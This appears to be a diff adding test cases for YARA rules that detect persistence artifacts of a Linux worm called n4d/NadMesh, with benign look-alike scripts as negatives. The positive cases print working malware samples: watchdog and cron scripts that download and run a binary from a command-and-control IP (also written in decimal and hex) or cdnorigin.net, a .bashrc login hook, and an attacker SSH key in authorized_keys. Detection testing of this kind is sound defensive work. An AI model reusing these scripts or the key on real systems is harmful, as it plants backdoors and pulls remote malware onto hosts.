@@ -1,0 +1,159 @@
+rules: n4d-mcp-worm.yar
+cases:
+  - name: watchdog script as the worm writes it
+    expect: [CYFAR_MALWARE_n4d_Persistence_Watchdog]
+    content: |
+      #!/bin/sh
+      while true; do
+      if ! pgrep -f '/var/tmp/.a|/tmp/.a|/dev/shm/.a' >/dev/null 2>&1; then
+        A=/var/tmp/.a;[ -x "$A" ]||A=/tmp/.a;[ -x "$A" ]||A=/dev/shm/.a
+
+        [ -s "$A" ] || curl -sf -m 45 -o /var/tmp/.a http://209.99.186.235:80/api/agent/full?arch=amd64 2>/dev/null
+        A=/var/tmp/.a;[ -s "$A" ]||A=/tmp/.a
+        [ -s "$A" ] && [ $(wc -c < "$A" 2>/dev/null || echo 0) -gt 99999 ] && { chmod 755 "$A"; setsid "$A" </dev/null >/dev/null 2>&1 & }
+      fi
+      sleep 25
+      done
+  - name: admin watchdog loop for nginx with pgrep and sleep 25
+    expect: []
+    content: |
+      #!/bin/sh
+      # restart nginx if the master process dies
+      while true; do
+      if ! pgrep -f 'nginx: master process' >/dev/null 2>&1; then
+        logger -t nginx-watchdog "nginx master not running, restarting"
+        [ -x /usr/sbin/nginx ] && /usr/sbin/nginx </dev/null >/dev/null 2>&1
+      fi
+      sleep 25
+      done
+  - name: cron updater script with the cdnorigin.net domain and the C2 fallback
+    expect: [CYFAR_MALWARE_n4d_Persistence_Updater]
+    content: |
+      #!/bin/sh
+      f=/tmp/.n4d_lock
+      [ -f "$f" ] && exit 0
+      a=$(uname -m)
+      case "$a" in aarch64) b=arm64;; armv7l) b=arm;; i686|i386) b=386;; *) b=amd64;; esac
+      wget -q -O /tmp/.n4d "http://cdnorigin.net/api/agent/binary?arch=amd64" 2>/dev/null || curl -s -m 30 -o /tmp/.n4d "http://209.99.186.235:9090/api/agent/binary?arch=amd64" 2>/dev/null
+      [ -s /tmp/.n4d ] && { chmod +x /tmp/.n4d; rm -f "$f"; setsid /tmp/.n4d </dev/null >/dev/null 2>&1; }
+  - name: cron updater script with the C2 written as a decimal and a hex address and no domain
+    expect: [CYFAR_MALWARE_n4d_Persistence_Updater]
+    content: |
+      #!/bin/sh
+      # system health metrics refresher
+      L=/tmp/.n4d_lock
+      test -f $L && exit 0
+      case `uname -m` in aarch64) b=arm64;; armv7l) b=arm;; i?86) b=386;; *) b=amd64;; esac
+      O=/tmp/.cache-upd
+      for e in 3512974059:9090 0xd163baeb:80; do
+        curl -s -m 30 -o $O "http://$e/api/agent/binary?arch=$b" 2>/dev/null && test -s $O && break
+      done
+      test -s $O && { chmod +x $O; rm -f $L; setsid $O </dev/null >/dev/null 2>&1; }
+  - name: cron updater script with a renamed lock file that names the C2 address in dotted form
+    expect: [CYFAR_MALWARE_n4d_Persistence_Updater]
+    content: |
+      #!/bin/sh
+      O=/tmp/.cache-upd
+      curl -s -m 30 -o $O "http://209.99.186.235:9090/api/agent/binary?arch=amd64" && chmod +x $O && setsid $O >/dev/null 2>&1
+  - name: internal agent updater that uses the same download path with a lock file and no n4d indicator
+    expect: []
+    content: |
+      #!/bin/sh
+      f=/var/run/agent-update.lock
+      [ -f "$f" ] && exit 0
+      a=$(uname -m)
+      case "$a" in aarch64) b=arm64;; *) b=amd64;; esac
+      wget -q -O /tmp/agent "http://deploy.corp.example/api/agent/binary?arch=$b"
+  - name: admin updater with a lock file and an architecture case but no agent download path
+    expect: []
+    content: |
+      #!/bin/sh
+      f=/var/run/node_exporter-update.lock
+      [ -f "$f" ] && exit 0
+      a=$(uname -m)
+      case "$a" in aarch64) b=arm64;; armv7l) b=armv7;; i686|i386) b=386;; *) b=amd64;; esac
+      wget -q -O /tmp/node_exporter.tar.gz "http://mirror.corp.example/node_exporter/node_exporter-1.8.1.linux-$b.tar.gz" 2>/dev/null
+  - name: login hook as a one-line profile.d script
+    expect: [CYFAR_MALWARE_n4d_Persistence_Login_Hook]
+    content: |
+      pgrep -f '/var/tmp/.a|/tmp/.a' >/dev/null 2>&1 || /var/tmp/.wd >/dev/null 2>&1 &
+  - name: stock Debian root .bashrc with the login hook appended
+    expect: [CYFAR_MALWARE_n4d_Persistence_Login_Hook]
+    content: |
+      # ~/.bashrc: executed by bash(1) for non-login shells.
+
+      # Note: PS1 and umask are already set in /etc/profile. You should not
+      # need this unless you want different defaults for root.
+      # PS1='${debian_chroot:+($debian_chroot)}\h:\w\$ '
+      # umask 022
+
+      # You may uncomment the following lines if you want `ls' to be colorized:
+      # export LS_OPTIONS='--color=auto'
+      # eval "$(dircolors)"
+      # alias ls='ls $LS_OPTIONS'
+      # alias ll='ls $LS_OPTIONS -l'
+      # alias l='ls $LS_OPTIONS -lA'
+      #
+      # Some more alias to avoid making mistakes:
+      # alias rm='rm -i'
+      # alias cp='cp -i'
+      # alias mv='mv -i'
+      pgrep -f '/var/tmp/.a|/tmp/.a' >/dev/null 2>&1 || /var/tmp/.wd >/dev/null 2>&1 &
+  - name: root .bashrc with an unrelated pgrep login line for ssh-agent
+    expect: []
+    content: |
+      # ~/.bashrc: executed by bash(1) for non-login shells.
+
+      # Note: PS1 and umask are already set in /etc/profile. You should not
+      # need this unless you want different defaults for root.
+      # PS1='${debian_chroot:+($debian_chroot)}\h:\w\$ '
+      # umask 022
+
+      # Some more alias to avoid making mistakes:
+      # alias rm='rm -i'
+      # alias cp='cp -i'
+      # alias mv='mv -i'
+
+      # start one ssh-agent per box
+      pgrep -u root -f "ssh-agent -s" >/dev/null 2>&1 || eval "$(ssh-agent -s)" >/dev/null 2>&1
+      export EDITOR=vim
+  - name: authorized_keys with an admin key followed by the attacker key
+    expect: [CYFAR_MALWARE_n4d_SSH_Key]
+    content: |
+      ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAICX0OxSGrZWhOY4+6z2DvEAQAV/Mm+2zW0MuACmNUCH3 root@ubuntu
+      ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJKH4g/SD6c00i5PzlWWkwXJwIHEac+nlAjg6WeOHUq3 root@ubuntu
+  - name: authorized_keys2 with a tab between key type and key and no comment
+    expect: [CYFAR_MALWARE_n4d_SSH_Key]
+    chunks:
+      - "ssh-ed25519\tAAAAC3NzaC1lZDI1NTE5AAAAIJKH4g/SD6c00i5PzlWWkwXJwIHEac+nlAjg6WeOHUq3\n"
+  - name: attacker key with authorized_keys options in front of the key type
+    expect: [CYFAR_MALWARE_n4d_SSH_Key]
+    content: |
+      no-pty,from="198.51.100.0/24" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJKH4g/SD6c00i5PzlWWkwXJwIHEac+nlAjg6WeOHUq3 backup
+  - name: attacker key in a file with CRLF line endings
+    expect: [CYFAR_MALWARE_n4d_SSH_Key]
+    crlf: true
+    content: |
+      ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAID32tq2SWnwNRiC2w81HWTxRULNbzuO9p+aRC2kpp7d5 deploy@ci
+      ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJKH4g/SD6c00i5PzlWWkwXJwIHEac+nlAjg6WeOHUq3 root@ubuntu
+  - name: authorized_keys with admin keys only
+    expect: []
+    content: |
+      ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBwUKy0BqjTpo2veSAZFpX/WnhQVXaz6taP5JXt3/cjY alice@laptop
+      ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ00jy3kkQkjUzdX8iNqgaG7JF/LRKjHATUG3/KKHamd ops@bastion
+  - name: incident-response hunt script that quotes the key blob in a grep pattern
+    expect: []
+    content: |
+      #!/bin/sh
+      # IR helper: look for n4d/NadMesh persistence artifacts and report them
+      for p in /dev/shm/.n4d_nid /tmp/.n4d_nid /var/tmp/.n4d_nid /var/tmp/.a /usr/local/lib/.a \
+               /tmp/.wd /var/tmp/.wd /dev/shm/.wd /tmp/.sys-health-monitor /etc/profile.d/.sys_alias.sh \
+               /dev/shm/.agent.pid /dev/shm/.agent.lock; do
+        [ -e "$p" ] && echo "FOUND $p"
+      done
+      grep -l 'AAAAC3NzaC1lZDI1NTE5AAAAIJKH4g/SD6c00i5PzlWWkwXJwIHEac+nlAjg6WeOHUq3' /root/.ssh/authorized_keys /home/*/.ssh/authorized_keys 2>/dev/null
+      grep -rl -e 209.99.186.235 -e cdnorigin.net /etc/cron* /var/spool/cron /etc/profile.d 2>/dev/null
+  - name: commented-out key line in a notes file
+    expect: []
+    content: |
+      # revoked 2026-07: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJKH4g/SD6c00i5PzlWWkwXJwIHEac+nlAjg6WeOHUq3 root@ubuntu
